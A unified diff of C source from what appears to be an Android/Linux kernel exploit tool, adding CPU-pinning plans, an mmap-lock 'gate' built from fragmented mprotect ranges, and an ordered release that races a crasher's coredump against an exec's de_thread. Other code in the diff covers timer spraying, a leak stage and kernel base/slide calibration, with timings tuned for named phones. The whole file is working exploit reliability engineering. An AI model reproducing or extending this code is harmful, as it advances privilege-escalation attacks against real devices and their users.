@@ -60,6 +60,9 @@
 #include "handoff_script.h"
 #include "kbuilds.h"
 #include "profile_fields.h"
+#include "profile/json.h"
+#include "support/cpu_alloc.h"
+#include "support/cpu_facts.h"
 #include "support/cpu_pin.h"
 #include "vrko/vrko_tag.h"
 
@@ -75,6 +78,12 @@
 /* How many verified repair rounds the fake stage may spend before it settles
  * for an honest failure (child and parent count the same rounds in lock-step). */
 #define UID_VERIFY_ROUNDS 6
+/* How long a helper waits for the plant's go before giving up.  The normal
+ * wait is the parent's capture/arm (tens to hundreds of ms); a helper whose
+ * target died pre-go must not spin forever -- it would keep the shared mm and
+ * its inherited descriptors (including the leak child's go-pipe write end)
+ * alive, leaving the parent's waitpid hanging. */
+#define HELPER_WAIT_MS 5000
 /* The lockers' mprotect range.  The hold it buys is the trigger's
  * contention, not a correctness constant; 50,000 (195 MB, the PoC's value)
  * was 10-35 ms per hold, and on 6.1 that stretched the plant's kill past the
@@ -166,6 +175,7 @@ static const char *g_handoff_targets_path;
 #define HANDOFF_TARGET_MAX 1200
 
 #define CHILD_HELLO 0x52445931
+struct child_hello { int magic; int cpu; int ok; };
 #define CHILD_MAGIC 0x50474552
 
 struct child_report
@@ -202,7 +212,11 @@ static volatile int g_dump_kill_seen = -1, g_dump_kill_pid;
 static int g_gate_env;
 static _Atomic int g_gate_go, g_gate_in, g_gate_hold_us, g_crasher_pid;
 static _Atomic int g_sentinel_pid;
-struct plant_ids { int tid, crasher, sentinel; };
+/* g_crashing is the crasher's userspace handshake: set after it is
+ * scheduled (post g_crash_now) and immediately before the fault.  The exec
+ * waits for it instead of guessing a head-start duration. */
+static _Atomic int g_crashing;
+struct plant_ids { int tid, crasher, sentinel, cpu, crasher_cpu; };
 /* TIMER_SPRAY_IDLE=1: the spray threads sleep instead of sched_yield in the
  * pre-burst wait, keeping the victim CPU free through the trigger. */
 static int g_spray_idle;
@@ -257,6 +271,141 @@ static struct cpu_layout g_cpus = {CPU_TRIG, CPU_TRIG, {1, 3, 3}, LOCKERS,
                                    {CPU_TRIG}, 1};
 /* Verified CPUs, ascending; and the `cpu <n>` diagnostic override (-1:none). */
 static int g_avail[TRACE_CPUS], g_n_avail;
+/* The rendezvous gate and the crasher get CPUs of their own: the gate must
+ * not be starved by the main target's spin on locker[0], and the crash must
+ * happen while the exec is still in de_thread. */
+static int g_gate_cpu = -1, g_crash_cpu = -1;
+static int g_wake_cpu = -1;
+/* Gate VMA count.  The hold is the fragmented mprotect walk, and its floor
+ * must cover the exec side's queueing; 50,000 matches the QEMU result on the
+ * HONOR Image.  The count shrinks on mmap failure because the tool cannot
+ * read vm.max_map_count (denied to its uid). */
+#define GATE_VMAS_DEFAULT 50000u
+/* The killable ordered release's first hold must cover the exec's arm->execve
+ * path, so its default is the 60,000 bound; the measured margins are in
+ * external/port/timer-killable-order-2026-12-12/README.md.  core_state keeps
+ * 50,000, the value its device gate used. */
+#define KILLABLE_GATE_VMAS 60000u
+#define GATE_VMAS_FLOOR 4000u
+static unsigned g_gate_vmas = GATE_VMAS_DEFAULT;
+static unsigned g_gate_vmas_used;
+/* In-run measurement: one shared page created by the parent before the plant
+ * fork.  Every field is a plain store or a vDSO clock read; nothing here is a
+ * syscall in the window. */
+struct plant_stage
+{
+    _Atomic unsigned stage, err, timeout;
+    _Atomic unsigned long long t[6]; /* core_state: 1 gate-in, 2 crash
+                                      * released, 3 crasher seen; killable:
+                                      * 1 ack, 2 timers done, 3 lockers
+                                      * started; both: 4 entering execve,
+                                      * 5 execve returned */
+    _Atomic unsigned long long t_crash_flag, t_crash_fault;
+    /* The killable killer: the old exec tid's vanish (the ESRCH observation)
+     * and the group-SIGKILL dispatch, plus its result.  tg->kill is the
+     * killer's own dispatch delay; t4->tg is the old leader's exit wait on
+     * the lockers (the exec's window), which the old kd conflated. */
+    _Atomic unsigned long long t_tid_gone, t_kill;
+    _Atomic int kill_ret, kill_errno;
+    /* The killable lockers' last hold per slot.  `in` is stored before the
+     * mprotect (which takes the mmap write lock) and `out` after it; `n`
+     * counts the holds.  in > out means that hold was still in flight when
+     * the parent read the slot after the reap.  With t_kill this says
+     * whether any locker held the lock when the group SIGKILL went out, and
+     * the gap (kill - out) when one did not -- the hold-continuity question
+     * the old kd could not answer. */
+    struct
+    {
+        _Atomic unsigned long long in, out;
+        _Atomic unsigned n;
+    } hold[LOCKERS];
+    _Atomic unsigned long long gate_hold_us;
+    _Atomic unsigned gate_vmas;
+    /* Ordered release (core_state, gate on): the second hold's timeline, the
+     * parent's two observations of the old main thread, and the two handshakes
+     * between them.  All times are CLOCK_MONOTONIC ns; the parent's reads are
+     * outside the critical window by construction (a different process). */
+    _Atomic unsigned long long t_h1_end;   /* gate: first hold returned */
+    _Atomic unsigned long long t_h2_arm;   /* gate: second hold requested */
+    _Atomic unsigned long long t_h2_end;   /* gate: second hold returned */
+    _Atomic unsigned long long h2_hold_us; /* gate: second hold duration */
+    _Atomic unsigned long long t_leader_d; /* parent: old main thread 'D' */
+    _Atomic unsigned long long t_leader_run; /* parent: old main thread left D */
+    _Atomic unsigned long long t_leader_gone; /* parent: takeover comm seen */
+    /* Parent: the takeover's first 'D' after the pid exchange -- its
+     * mmap_read_lock_killable on the old mm waiting on the lock.  Absent within
+     * the observation window = the read was granted and the exec passed: the
+     * per-plant verdict the QEMU rwsem probe gives, readable on the device. */
+    _Atomic unsigned long long t_exec_d;
+    _Atomic int h2_go;     /* parent -> gate: the leader was seen blocked */
+    _Atomic int sched_err; /* ordered-release failure code (0 = none) */
+    /* The exit-work lever's prep, done by the old main thread before the
+     * parent releases the plant: unshare(CLONE_FILES) plus the opened
+     * descriptors whose exit-time close delays Z. */
+    _Atomic int prep_done;
+    _Atomic int prep_nfiles;
+    _Atomic int prep_unshared;
+};
+static struct plant_stage *g_stage_page;
+
+/* Ordered-release schedule (timer-core-state-ordered-release-plan.md).  The
+ * second hold is the one that keeps the crash's write behind the old main
+ * thread's read and ahead of the takeover's next read; the parent's 'D'
+ * observation is what arms the transition, so a plant where the leader was not
+ * queued on the first hold fails closed instead of racing. */
+#define SCHED_ERR_NO_D 1  /* the leader was never seen blocked on hold 1 */
+#define SCHED_ERR_NO_H2 2 /* the second hold never reached the gate */
+static int g_order;
+/* TIMER_ORDER=0 selects the old single-hold shape while keeping the gate on:
+ * a bring-up control for the device series, never set by the app. */
+static int g_order_env = 1;
+/* B: the minimum margin the second hold must leave after the leader is gone
+ * (a checker threshold; the release itself is the mprotect return).  There is
+ * no A: the crash is released as soon as the second hold is armed, and the
+ * guard against it overtaking that hold is the coredump pre-wait itself
+ * (measured 0.4-2 ms, far longer than the gate's store-to-mprotect gap). */
+static unsigned long long g_order_wait_b_ns = 2000000ull;  /* 2 ms */
+#define ORDER_B_MAX_NS 50000000ull
+/* The exit-work lever (timer-core-state-ordered-release-plan.md §7): the old
+ * main thread takes a private file table after the exec thread exists and
+ * opens this many descriptors; its exit_files closes them before exit_notify,
+ * delaying Z so the crash's write is queued before the takeover's read.  On
+ * the diting's little cluster the close costs ~1 us/fd, so the default is
+ * ~5.4 ms; the bound keeps base Z + D + B inside the gate's S0 hold. */
+#define EXIT_FILES_DEFAULT 6000
+/* The killable lever's measured pad: it doubles the leader's post-read exit
+ * delay (50-95 ms on the POCO) while its second hold covers 0.37-1.18 s. */
+#define KILLABLE_EXIT_FILES 13000
+#define EXIT_FILES_MAX 13000
+static int g_exit_files = EXIT_FILES_DEFAULT;
+
+
+static unsigned long long now_ns(void)
+{
+    struct timespec ts;
+
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (unsigned long long)ts.tv_sec * 1000000000ull +
+           (unsigned long long)ts.tv_nsec;
+}
+
+static void stage_mark(unsigned n)
+{
+    if (!g_stage_page)
+        return;
+    atomic_store(&g_stage_page->t[n], now_ns());
+    atomic_store(&g_stage_page->stage, n);
+}
+/* CPU-only preemption margin after the crasher's g_crashing flag: covers the
+ * crasher being preempted between the store and its fault.  The event itself
+ * is the flag, not a duration. */
+static unsigned long g_gate_spin = 50000;
+/* The bound on the exec's wait for g_crashing: a starved crasher must not
+ * hang the plant (the plant then degrades to the old unbounded-order case and
+ * is retried). */
+static unsigned long g_crash_wait = 50000000;
+static void *g_gate_base;
+static size_t g_gate_len;
 static int g_victim_pref = -1;
 static unsigned long long g_base;
 static unsigned long long g_slide;
@@ -313,25 +462,12 @@ static int wake_create(void)
  * with the landing.  The log CPU is the fallback. */
 static int wake_cpu(void)
 {
-    for (int i = 0; i < g_n_avail; i++)
-    {
-        int c = g_avail[i], used = 0;
-
-        if (c == g_cpus.victim || c == g_cpus.log)
-            used = 1;
-        for (int k = 0; k < g_cpus.n_locker; k++)
-            if (c == g_cpus.locker[k])
-                used = 1;
-        if (!used)
-            return c;
-    }
-    return g_cpus.log;
+    return g_wake_cpu >= 0 ? g_wake_cpu : g_cpus.log;
 }
 
 
 static void logf(const char *fmt, ...);
 static int task_state(int pid);
-static int task_wchan(int pid, char *buf, size_t cap);
 
 static void slab_usage(const char *tag)
 {
@@ -393,22 +529,6 @@ static int pin_cpu(int cpu, const char *who)
     }
     return 0;
 }
-/* Pin to `pref`; on refusal take any verified CPU except `avoid`.  Used by
- * the roles that must not land on the victim (the crasher, the spray). */
-static int pin_away(int pref, int avoid, const char *who)
-{
-    if (pref != avoid && !pin_cpu(pref, who))
-        return 0;
-    for (int i = 0; i < g_n_avail; i++)
-        if (g_avail[i] != avoid && g_avail[i] != pref &&
-            !pin_cpu(g_avail[i], who))
-        {
-            logf("[cpu] %s: moved to cpu%d\n", who, g_avail[i]);
-            return 0;
-        }
-    logf("[cpu] %s: no CPU away from cpu%d accepted\n", who, avoid);
-    return -1;
-}
 /* Pin to `pref`; on refusal take any verified CPU.  The role's preference is
  * best-effort; the refusal is logged either way. */
 static int pin_role(int pref, const char *who)
@@ -425,122 +545,334 @@ static int pin_role(int pref, const char *who)
     logf("[cpu] %s: no verified CPU accepted\n", who);
     return -1;
 }
-/* The CPU's hardware maximum frequency in kHz, or 0 when cpufreq is not
- * exposed.  The victim and the logger take the fastest verified CPUs (the
- * GhostLock rule): the exec path, the crash and the free all run there. */
-static unsigned long cpu_max_freq(int cpu)
+
+/* --- the allocation facts and the plan (2026-12-07) -----------------------
+ * gather_facts(): the shared syscall/sysfs gatherer (support/cpu_facts.h)
+ * fills the facts; the pure allocator is support/cpu_alloc.h.  pin_request() applies a plan CPU and falls back through the
+ * allocator's ranked selection when the pin is refused.  The normative
+ * description is docs/analysis/timer-cpu-allocation-spec.md.
+ */
+static struct cpu_fact g_facts[CPU_ALLOC_MAX_CPUS];
+static int g_n_facts;
+static struct cpu_status g_status;
+static struct pinning_layout g_layout;
+static int g_exec_cpu = -1;
+static _Atomic int g_crasher_cpu = -1;
+static _Atomic int g_layout_err;
+
+static void layout_fail(const char *fmt, ...) __attribute__((noreturn));
+
+static void layout_fail(const char *fmt, ...)
 {
-    /* The shared core's cpuinfo_max_freq/scaling_max_freq read. */
-    return (unsigned long)cpu_pin_max_khz(cpu);
+    va_list ap;
+
+    va_start(ap, fmt);
+    vprintf(fmt, ap);
+    va_end(ap);
+    (void)fsync(STDOUT_FILENO);
+    _exit(4);
 }
+
+/* The target-side helper failure: a CLONE_VM helper exiting alone would hang
+ * the exec's waits, so it publishes the error in the shared mm and exits; the
+ * exec aborts and the parent sees the ids pipe close. */
+static void target_layout_err(const char *fmt, ...) __attribute__((noreturn));
+
+static void target_layout_err(const char *fmt, ...)
+{
+    va_list ap;
+
+    va_start(ap, fmt);
+    vprintf(fmt, ap);
+    va_end(ap);
+    (void)fsync(STDOUT_FILENO);
+    atomic_store(&g_layout_err, 1);
+    _exit(4);
+}
+
+/* The shared facts/census gatherer (support/cpu_facts.h): the same 16 exact-
+ * pin rounds and core_ctl reads the compat carrier now uses, from one home. */
+static void gather_facts(void)
+{
+    g_n_facts = cpu_facts_gather(g_facts, CPU_ALLOC_MAX_CPUS,
+                                 CPU_FACTS_ALLOWED_MASK,
+                                 CPU_FACTS_CENSUS_ROUNDS,
+                                 CPU_FACTS_CENSUS_GAP_US);
+}
+
+static unsigned long fact_freq(int cpu)
+{
+    for (int i = 0; i < g_n_facts; i++)
+        if (g_facts[i].cpu == cpu)
+            return g_facts[i].freq;
+    return 0;
+}
+
+/* The planned/actual masks are CPU sets; the timer's callers sometimes need
+ * the list form (the locker slots, the leak mask, the spray). */
+static int mask_list(unsigned m, int *out, int max)
+{
+    int n = 0;
+
+    for (int i = 0; i < CPU_ALLOC_MAX_CPUS && n < max; i++)
+        if (m & (1u << i))
+            out[n++] = i;
+    return n;
+}
+
+/* Pin a request at a specific CPU.  On refusal (or a co-residency conflict)
+ * walk the request's ranked fallback: the conflicting requests' planned and
+ * actual CPUs and the refused one are excluded; the last resort is the
+ * request's may_share partner (the logger).  Returns the landed CPU or the
+ * request's failure code. */
+static int pin_at(int req, int cpu, const char *who)
+{
+    int fb;
+    int rc;
+
+    if (req < 0)
+        return CPU_ALLOC_E_REQUEST;
+    if (cpu >= 0 && !pin_cpu(cpu, who))
+    {
+        rc = pinning_pin(&g_layout, &g_status, req, cpu);
+        if (rc == CPU_ALLOC_OK)
+            return cpu;
+        logf("[cpu] %s: cpu%d conflicts with a held request (%s)\n", who, cpu,
+             cpu_alloc_status_name(rc));
+    }
+    fb = pinning_fallback(&g_layout, &g_status, req, cpu);
+    if (fb < 0)
+    {
+        logf("[-] layout: %s: no fallback (%s)\n", who,
+             cpu_alloc_status_name(fb));
+        return fb;
+    }
+    if (pin_cpu(fb, who))
+        return -1;
+    if (pinning_pin(&g_layout, &g_status, req, fb) != CPU_ALLOC_OK)
+        return CPU_ALLOC_E_NO_CPU;
+    {
+        int sh = pinning_shared_with(&g_layout, req);
+
+        if (sh >= 0)
+            logf("[cpu] %s shares cpu%d with %s\n", who, fb,
+                 g_layout.req[sh].name);
+    }
+    return fb;
+}
+
+static int pin_request(int req, const char *who)
+{
+    if (req < 0)
+        return CPU_ALLOC_E_REQUEST;
+    return pin_at(req, pinning_planned_cpu(&g_layout, req), who);
+}
+
+/* A mask pin: the thread may run on any active member; returns the CPU it
+ * actually reports (or -1).  Used by the logger/leak, whose readers follow
+ * the actual CPU. */
+static int pin_mask(const int *mask, int n, const char *who)
+{
+    cpu_set_t set;
+
+    if (n <= 0)
+        return -1;
+    CPU_ZERO(&set);
+    for (int i = 0; i < n; i++)
+        CPU_SET(mask[i], &set);
+    if (sched_setaffinity(0, sizeof(set), &set))
+    {
+        logf("[cpu] %s: mask refused (%s)\n", who, strerror(errno));
+        return -1;
+    }
+    return sched_getcpu();
+}
+
 /*
  * Derive the layout from the running mask.  Each allowed CPU is probed once
  * (the pin's own read-back is the availability evidence); the victim and the
  * logger take the fastest verified CPUs, the lockers the next ones, and the
  * spray covers every verified CPU starting with the victim.
  */
-static void derive_cpus(void)
+static int derive_cpus(void)
 {
-    cpu_set_t set;
-    int allowed[TRACE_CPUS], n_allowed = 0;
-    int victim = -1, lg = -1, vi = -1, li = -1;
-    unsigned long freq[TRACE_CPUS] = {0};
+    int trig = TRIGGER == TRIGGER_CORE_STATE ? CPU_ALLOC_TRIGGER_CORE_STATE
+                                             : CPU_ALLOC_TRIGGER_KILLABLE;
+    int rc;
 
-    CPU_ZERO(&set);
-    if (sched_getaffinity(0, sizeof(set), &set))
+    gather_facts();
+    for (int i = 0; i < g_n_facts; i++)
     {
-        logf("[cpu] sched_getaffinity failed (%s); compiled layout\n",
-             strerror(errno));
-        pin_cpu(g_cpus.log, "main");
-        return;
+        const struct cpu_fact *f = &g_facts[i];
+
+        logf("[layout] cpu%d %s freq=%lu cls=S%d probes=%d refusals=%d "
+             "ctl=%d/%d/%d/%d/%d/%d%s\n",
+             f->cpu, f->allowed ? "allowed" : "denied", f->freq,
+             cpu_alloc_class(f), f->probes, f->refusals, f->ctl_present,
+             f->ctl_enable, f->ctl_min, f->ctl_max, f->ctl_active,
+             f->ctl_need, f->ctl_paused ? " paused" : "");
     }
-    for (int c = 0; c < TRACE_CPUS; c++)
-        if (CPU_ISSET(c, &set))
-            allowed[n_allowed++] = c;
-    for (int i = 0; i < n_allowed; i++)
-        if (cpu_pin_probe(allowed[i]))
-            g_avail[g_n_avail++] = allowed[i];
-    if (!g_n_avail)
-    {
-        logf("[cpu] no allowed CPU accepts a pin; compiled layout\n");
-        pin_cpu(g_cpus.log, "main");
-        return;
-    }
-    for (int i = 0; i < g_n_avail; i++)
-        freq[i] = cpu_max_freq(g_avail[i]);
-    logf("[cpu] freqs");
-    for (int i = 0; i < g_n_avail; i++)
-        logf(" cpu%d=%lu", g_avail[i], freq[i]);
-    logf("\n");
-    /* The `cpu <n>` diagnostic override wins when verified. */
     if (g_victim_pref >= 0)
-        for (int i = 0; i < g_n_avail; i++)
-            if (g_avail[i] == g_victim_pref)
-            {
-                vi = i;
-                break;
-            }
-    if (vi < 0 && g_victim_pref >= 0)
-        logf("[cpu] victim preference cpu%d is not verified\n", g_victim_pref);
-    /* Else the fastest verified CPU, ties to the lowest id. */
-    if (vi < 0)
-        for (int i = 0; i < g_n_avail; i++)
-            if (freq[i] && (vi < 0 || freq[i] > freq[vi]))
-                vi = i;
-    /* No cpufreq exposed: the compiled preference, else the first verified. */
-    if (vi < 0)
-        for (int i = 0; i < g_n_avail; i++)
-            if (g_avail[i] == CPU_TRIG)
-            {
-                vi = i;
-                break;
-            }
-    if (vi < 0)
-        vi = 0;
-    victim = g_avail[vi];
-    /* The logger takes the fastest remaining verified CPU. */
-    for (int i = 0; i < g_n_avail; i++)
-        if (i != vi && freq[i] && (li < 0 || freq[i] > freq[li]))
-            li = i;
-    if (li < 0)
-        for (int i = 0; i < g_n_avail; i++)
-            if (i != vi)
-            {
-                li = i;
-                break;
-            }
-    if (li < 0)
-        li = vi;
-    lg = g_avail[li];
-    g_cpus.victim = victim;
-    g_cpus.log = lg;
-    g_cpus.n_locker = 0;
-    for (int i = 0; i < g_n_avail && g_cpus.n_locker < LOCKERS; i++)
-        if (g_avail[i] != victim && g_avail[i] != lg)
-            g_cpus.locker[g_cpus.n_locker++] = g_avail[i];
-    for (int i = 0; i < g_n_avail && g_cpus.n_locker < LOCKERS; i++)
-        if (g_avail[i] != victim)
-            g_cpus.locker[g_cpus.n_locker++] = g_avail[i];
-    if (!g_cpus.n_locker)
+        logf("[cpu] the cpu-preference argument is not applied by the allocator\n");
+    memset(&g_status, 0, sizeof(g_status));
     {
-        g_cpus.locker[0] = victim;
-        g_cpus.n_locker = 1;
+        int n = 0;
+
+        for (int i = 0; i < g_n_facts && n < CPU_ALLOC_MAX_CPUS; i++)
+            g_status.cpu[n++] = g_facts[i];
+        g_status.n = n;
     }
-    g_cpus.n_spray = 0;
-    g_cpus.spray[g_cpus.n_spray++] = victim;
-    for (int i = 0; i < g_n_avail; i++)
-        if (g_avail[i] != victim)
-            g_cpus.spray[g_cpus.n_spray++] = g_avail[i];
-    logf("[cpu] layout victim=%d(%lu) log=%d(%lu) lockers=", victim, freq[vi],
-         lg, freq[li]);
-    for (int i = 0; i < g_cpus.n_locker; i++)
-        logf("%s%d", i ? "," : "", g_cpus.locker[i]);
-    logf(" spray=");
-    for (int i = 0; i < g_cpus.n_spray; i++)
-        logf("%s%d", i ? "," : "", g_cpus.spray[i]);
-    logf(" (verified %d/%d)\n", g_n_avail, n_allowed);
-    pin_role(g_cpus.log, "main");
+    rc = cpu_timer_layout_init(&g_layout, trig);
+    if (rc != CPU_ALLOC_OK)
+    {
+        logf("[-] layout: %s\n", cpu_alloc_status_name(rc));
+        return -1;
+    }
+    if (pinning_activate(&g_layout, "victim") < 0 ||
+        pinning_activate(&g_layout, "logger") < 0)
+    {
+        logf("[-] layout: %s\n", cpu_alloc_status_name(CPU_ALLOC_E_REQUEST));
+        return -1;
+    }
+    rc = pinning_plan_active(&g_layout, &g_status);
+    if (rc != CPU_ALLOC_OK)
+    {
+        logf("[-] layout: %s\n", cpu_alloc_status_name(rc));
+        return -1;
+    }
+    g_n_avail = 0;
+    for (int i = 0; i < g_n_facts; i++)
+        if (g_facts[i].probe_ok)
+            g_avail[g_n_avail++] = g_facts[i].cpu;
+    g_cpus.victim = pinning_planned_cpu(
+        &g_layout, pinning_find(&g_layout, "victim"));
+    g_cpus.log = pinning_planned_cpu(
+        &g_layout, pinning_find(&g_layout, "logger"));
+    logf("[cpu] startup victim=%d(%lu) log=%d(%lu) (verified %d)\n",
+         g_cpus.victim, fact_freq(g_cpus.victim), g_cpus.log,
+         fact_freq(g_cpus.log), g_n_avail);
+    {
+        int lg = pin_request(pinning_find(&g_layout, "logger"), "main");
+
+        if (lg < 0)
+        {
+            logf("[-] layout: no logger cpu\n");
+            return -1;
+        }
+        g_cpus.log = lg;
+    }
+    return 0;
 }
+
+/* The leak stage: its interval is the leak only.  The leak and the wake are
+ * deactivated at the plant, so the plant reuses their CPUs; no future request
+ * is reserved here (the intervals do not overlap). */
+static int plan_leak_cpus(void)
+{
+    int rc;
+
+    (void)pinning_activate(&g_layout, "leak");
+    (void)pinning_activate(&g_layout, "wake");
+    rc = pinning_plan_active(&g_layout, &g_status);
+    if (rc != CPU_ALLOC_OK)
+    {
+        /* The wake is a spin-page hint, not a pinned role: drop it and let
+         * wake_cpu() fall back to the logger rather than fail the leak. */
+        int w = pinning_find(&g_layout, "wake");
+
+        if (w >= 0)
+        {
+            (void)pinning_deactivate(&g_layout, w);
+            logf("[!] layout: wake dropped (%s); it uses the logger\n",
+                 cpu_alloc_status_name(rc));
+            rc = pinning_plan_active(&g_layout, &g_status);
+        }
+    }
+    if (rc != CPU_ALLOC_OK)
+    {
+        logf("[-] layout: leak plan failed (%s)\n", cpu_alloc_status_name(rc));
+        return -1;
+    }
+    g_wake_cpu = pinning_planned_cpu(
+        &g_layout, pinning_find(&g_layout, "wake"));
+    return 0;
+}
+
+/* The plant stage: its interval starts here.  The leak and the wake ended
+ * with the leak, so they are deactivated first and their CPUs are reusable;
+ * the plant requests are reactivated per attempt, so a retired helper's CPU
+ * is free for the next plan. */
+static int plan_plant_cpus(void)
+{
+    static const char *const ended[] = { "leak", "wake" };
+    static const char *const names[] = {
+        "gate", "crash", "locker", "after-spray", "sentinel", "leader"};
+    unsigned i;
+    int rc;
+
+    for (i = 0; i < sizeof(ended) / sizeof(ended[0]); i++)
+    {
+        int r = pinning_find(&g_layout, ended[i]);
+
+        if (r >= 0)
+            (void)pinning_deactivate(&g_layout, r);
+    }
+    for (i = 0; i < sizeof(names) / sizeof(names[0]); i++)
+    {
+        int r = pinning_find(&g_layout, names[i]);
+
+        if (r >= 0)
+            (void)pinning_deactivate(&g_layout, r);
+    }
+    for (i = 0; i < sizeof(names) / sizeof(names[0]); i++)
+    {
+        /* The gate-off diagnostic keeps the original crash-first shape: no
+         * gate, and the crasher rides the victim (see crasher_fn). */
+        if (!g_gate_env &&
+            (strcmp(names[i], "gate") == 0 || strcmp(names[i], "crash") == 0))
+            continue;
+        (void)pinning_activate(&g_layout, names[i]);
+    }
+    rc = pinning_plan_active(&g_layout, &g_status);
+    if (rc != CPU_ALLOC_OK)
+    {
+        logf("[-] layout: plant plan failed (%s)\n",
+             cpu_alloc_status_name(rc));
+        return -1;
+    }
+    {
+        int list[LOCKERS];
+        int n = mask_list(
+            pinning_mask(&g_layout, pinning_find(&g_layout, "locker")), list,
+            LOCKERS);
+
+        if (n == 0)
+        {
+            list[0] = g_cpus.log;
+            n = 1;
+        }
+        g_cpus.n_locker = n;
+        for (int k = 0; k < n; k++)
+            g_cpus.locker[k] = list[k];
+    }
+    g_cpus.n_spray = mask_list(
+        pinning_mask(&g_layout, pinning_find(&g_layout, "after-spray")),
+        g_cpus.spray, TRACE_CPUS);
+    g_gate_cpu = pinning_planned_cpu(
+        &g_layout, pinning_find(&g_layout, "gate"));
+    g_crash_cpu = pinning_planned_cpu(
+        &g_layout, pinning_find(&g_layout, "crash"));
+    logf("[cpu] layout victim=%d(%lu) log=%d(%lu) lockers=", g_cpus.victim,
+         fact_freq(g_cpus.victim), g_cpus.log, fact_freq(g_cpus.log));
+    for (int k = 0; k < g_cpus.n_locker; k++)
+        logf("%s%d", k ? "," : "", g_cpus.locker[k]);
+    logf(" gate=%d crash=%d wake=%d spray=", g_gate_cpu, g_crash_cpu, g_wake_cpu);
+    for (int k = 0; k < g_cpus.n_spray; k++)
+        logf("%s%d", k ? "," : "", g_cpus.spray[k]);
+    logf("\n");
+    return 0;
+}
+
 static unsigned u32(const unsigned char *b, size_t o)
 {
     unsigned v;
@@ -850,12 +1182,14 @@ static int discover_page_types(unsigned char *raw)
     size_t len = 1024 * PAGE;
     unsigned char *m;
     long n;
+    int d0 = -1, d1 = -1;
 
     trace_stop();
     wr(TR "/trace", "\n");
     for (int c = 0; c < 8; c++)
         drain_cpu(c);
     trace_start();
+    d0 = sched_getcpu();
     m = mmap(NULL, len, PROT_READ | PROT_WRITE,
              MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (m == MAP_FAILED)
@@ -867,10 +1201,20 @@ static int discover_page_types(unsigned char *raw)
         m[i] = 1;
     munmap(m, len);
     usleep(30000);
+    d1 = sched_getcpu();
     trace_stop();
 
-    /* The probe pages were touched by this (logger) thread. */
-    n = read_cpu(g_cpus.log, raw, 32u << 20);
+    /* The probe pages were touched by this (logger) thread; read the CPU(s)
+     * it actually ran on across the churn. */
+    n = read_cpu(d0, raw, 24u << 20);
+    if (d1 != d0)
+    {
+        size_t off = n > 0 ? (size_t)n : 0;
+        long n2 = read_cpu(d1, raw + off, (32u << 20) - off);
+
+        if (n2 > 0)
+            n += n2;
+    }
     if (n <= 0)
         return -1;
     for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
@@ -1190,8 +1534,10 @@ static unsigned long long calibrate_base(unsigned char *raw)
     unsigned long long ptrs[512];
     int hc = 0, rn = 0, made = 0, me = getpid();
     long n;
+    int d0 = -1, d1 = -1;
 
     trace_start();
+    d0 = sched_getcpu();
     for (int i = 0; i < 512; i++)
     {
         struct sigevent ev;
@@ -1204,9 +1550,19 @@ static unsigned long long calibrate_base(unsigned char *raw)
         made++;
     }
     usleep(3000);
+    d1 = sched_getcpu();
     trace_stop();
-    /* The calibration timers were created by this (logger) thread. */
-    n = read_cpu(g_cpus.log, raw, 32u << 20);
+    /* The calibration timers were created by this (logger) thread; read the
+     * CPU(s) it actually ran on across the loop. */
+    n = read_cpu(d0, raw, 24u << 20);
+    if (d1 != d0)
+    {
+        size_t off = n > 0 ? (size_t)n : 0;
+        long n2 = read_cpu(d1, raw + off, (32u << 20) - off);
+
+        if (n2 > 0)
+            n += n2;
+    }
     if (n <= 0)
         return 0;
 
@@ -1317,44 +1673,229 @@ static int prepare_fragmented_range(void)
     return 0;
 }
 
+/* One gate count: mapped PROT_READ, mprotected PROT_NONE at the rendezvous.
+ * A change of protection, so the walk is not a no-op. */
+static int try_gate_range(unsigned pages)
+{
+    size_t len = (size_t)pages * PAGE;
+    int fd = (int)syscall(SYS_memfd_create, "gate-page", 1);
+    void *base;
+
+    if (fd < 0)
+        return -1;
+    if (ftruncate(fd, PAGE))
+    {
+        close(fd);
+        return -1;
+    }
+    base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (base == MAP_FAILED)
+    {
+        close(fd);
+        return -1;
+    }
+    for (unsigned long i = 0; i < pages; i++)
+    {
+        void *want = (char *)base + i * PAGE;
+
+        if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
+        {
+            close(fd);
+            munmap(base, len);
+            return -1;
+        }
+    }
+    close(fd);
+    g_gate_base = base;
+    g_gate_len = len;
+    g_gate_vmas_used = pages;
+    return 0;
+}
+
+/* The gate's own fragmented range.  The tool cannot read vm.max_map_count, so
+ * a count the device refuses degrades instead of failing the plant. */
+static int prepare_gate_range(void)
+{
+    unsigned n = g_gate_vmas;
+
+    for (;;)
+    {
+        if (!try_gate_range(n))
+            return 0;
+        if (n <= GATE_VMAS_FLOOR)
+            break;
+        n /= 2;
+        if (n < GATE_VMAS_FLOOR)
+            n = GATE_VMAS_FLOOR;
+    }
+    return -1;
+}
+
 static int locker_fn(void *x)
 {
     int prot = PROT_NONE;
     unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
     (void)x;
-    pin_away(g_cpus.locker[slot % (unsigned)g_cpus.n_locker], g_cpus.victim,
-             "locker");
-    while (!atomic_load(&g_go))
-        sched_yield();
+    {
+        int lc = pin_at(pinning_find(&g_layout, "locker"),
+                        g_cpus.locker[slot % (unsigned)g_cpus.n_locker],
+                        "locker");
+
+        if (lc < 0)
+        {
+            lc = g_cpus.log;
+            if (pin_cpu(lc, "locker"))
+                target_layout_err("[-] layout: locker pin failed\n");
+            logf("[!] layout: locker sharing the logger cpu%d\n", lc);
+            (void)pinning_pin(&g_layout, &g_status,
+                              pinning_find(&g_layout, "locker"), lc);
+        }
+    }
+    {
+        unsigned long long deadline = now_ns() + (HELPER_WAIT_MS * 1000000ull);
+
+        while (!atomic_load(&g_go))
+        {
+            if (now_ns() > deadline)
+            {
+                logf("[!] locker: go timeout; exiting\n");
+                _exit(0);
+            }
+            sched_yield();
+        }
+    }
     atomic_fetch_add(&g_locker_started, 1);
+    if (g_order)
+    {
+        /* Ordered release: slot 0 is the second gate; the other slots idle
+         * (their contention would only delay the leader's read at the first
+         * hold's release).  The second gate requests its hold on the parent's
+         * 'D' observation, while the first hold still owns the lock, so the
+         * request queues behind the first hold and behind the leader's read.
+         * At the first hold's release the readers are granted and this hold
+         * is handed the lock next; the crash's coredump write, released on
+         * the same observation, queues behind it.  A request issued after the
+         * first hold's return (the previous shape) could reach the lock after
